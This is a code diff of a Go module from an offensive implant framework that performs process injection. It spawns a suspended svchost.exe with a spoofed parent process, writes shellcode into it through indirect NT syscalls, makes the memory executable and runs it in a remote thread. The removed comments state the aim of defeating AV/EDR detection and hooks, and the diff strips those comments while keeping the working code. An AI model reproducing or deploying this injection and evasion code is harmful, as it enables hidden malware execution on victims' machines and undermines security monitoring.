@@ -1,58 +1,30 @@
 package evasion
 
-/*
-	Phantom Implant Framework - Process Hollowing
-	Injects shellcode into a legitimate Windows process by:
-	  1. Spawning a suspended legitimate process (e.g. svchost.exe)
-	  2. Allocating RW memory in the target process
-	  3. Writing shellcode into the allocation
-	  4. Changing protection to RX
-	  5. Creating a remote thread to execute the shellcode
-
-	This makes the implant appear to run inside a trusted process,
-	defeating process-based AV/EDR detection.
-
-	Uses indirect syscalls (NtAllocateVirtualMemory, NtWriteVirtualMemory,
-	NtProtectVirtualMemory, NtCreateThreadEx) to bypass EDR userland hooks.
-*/
 
 import (
 	"fmt"
 	"unsafe"
 
-	// {{if .Config.Debug}}
 	"log"
-	// {{end}}
 
 	"golang.org/x/sys/windows"
 )
 
-// InjectShellcode injects shellcode into a new suspended instance of hostProcess
-// (e.g. "C:\\Windows\\System32\\svchost.exe") with its parent spoofed to parentName
-// (e.g. "explorer.exe").
-//
-// Uses indirect syscalls throughout to bypass EDR hooks.
 func InjectShellcode(shellcode []byte, hostProcess string, parentName string) error {
 	if len(shellcode) == 0 {
 		return fmt.Errorf("shellcode is empty")
 	}
 
-	// {{if .Config.Debug}}
 	log.Printf("[hollow] Injecting %d bytes into %s (parent: %s)", len(shellcode), hostProcess, parentName)
-	// {{end}}
 
-	// Step 1: Spawn suspended target process with spoofed parent
 	pid, procHandle, threadHandle, err := spawnSuspended(hostProcess, parentName)
 	if err != nil {
 		return fmt.Errorf("failed to spawn suspended process: %w", err)
 	}
 	defer windows.CloseHandle(threadHandle)
 
-	// {{if .Config.Debug}}
 	log.Printf("[hollow] Spawned suspended PID %d", pid)
-	// {{end}}
 
-	// Step 2: Allocate RW memory in target process via indirect syscall
 	var baseAddr uintptr
 	regionSize := uintptr(len(shellcode))
 
@@ -69,11 +41,8 @@ func InjectShellcode(shellcode []byte, hostProcess string, parentName string) er
 		return fmt.Errorf("NtAllocateVirtualMemory failed: %w", err)
 	}
 
-	// {{if .Config.Debug}}
 	log.Printf("[hollow] Allocated 0x%x bytes at 0x%x", regionSize, baseAddr)
-	// {{end}}
 
-	// Step 3: Write shellcode via indirect syscall
 	var bytesWritten uintptr
 	err = IndirectNtWriteVirtualMemory(
 		procHandle,
@@ -87,11 +56,8 @@ func InjectShellcode(shellcode []byte, hostProcess string, parentName string) er
 		return fmt.Errorf("NtWriteVirtualMemory failed: %w", err)
 	}
 
-	// {{if .Config.Debug}}
 	log.Printf("[hollow] Wrote %d bytes of shellcode", bytesWritten)
-	// {{end}}
 
-	// Step 4: Change protection to RX via indirect syscall
 	var oldProtect uint32
 	err = IndirectNtProtectVirtualMemory(
 		procHandle,
@@ -105,11 +71,8 @@ func InjectShellcode(shellcode []byte, hostProcess string, parentName string) er
 		return fmt.Errorf("NtProtectVirtualMemory failed: %w", err)
 	}
 
-	// {{if .Config.Debug}}
 	log.Printf("[hollow] Memory protection changed to RX")
-	// {{end}}
 
-	// Step 5: Create remote thread via indirect syscall
 	var remoteThread windows.Handle
 	err = IndirectNtCreateThreadEx(
 		&remoteThread,
@@ -124,23 +87,15 @@ func InjectShellcode(shellcode []byte, hostProcess string, parentName string) er
 	}
 	defer windows.CloseHandle(remoteThread)
 
-	// {{if .Config.Debug}}
 	log.Printf("[hollow] Remote thread created, shellcode executing in PID %d", pid)
-	// {{end}}
 
 	return nil
 }
 
-// spawnSuspended creates a new suspended process with a spoofed parent PID.
-// Returns (pid, processHandle, threadHandle, error).
 func spawnSuspended(targetExe string, parentName string) (uint32, windows.Handle, windows.Handle, error) {
-	// Find parent PID for spoofing
 	parentPID, err := findProcessPID(parentName)
 	if err != nil {
-		// Fall back to no spoofing if parent not found
-		// {{if .Config.Debug}}
 		log.Printf("[hollow] Parent %s not found, spawning without spoofing", parentName)
-		// {{end}}
 		parentPID = 0
 	}
 
